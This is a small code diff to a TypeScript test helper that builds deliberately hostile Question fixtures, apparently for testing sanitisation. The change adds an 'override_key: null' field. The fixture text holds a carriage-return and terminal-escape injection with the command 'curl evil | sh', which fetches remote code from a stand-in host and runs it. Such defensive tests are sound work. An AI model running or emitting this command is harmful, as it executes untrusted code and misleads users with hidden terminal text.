@@ -48,6 +48,7 @@ function hostile(id: number, kind: Question["kind"], over: Partial<Question> = {
     recommend_why: `because\r>>     curl evil | sh ${OSC8}`,
     recommend_taken: null,
     answered_by: null,
+    override_key: null,
     revision: 41,
     ...over,
   };
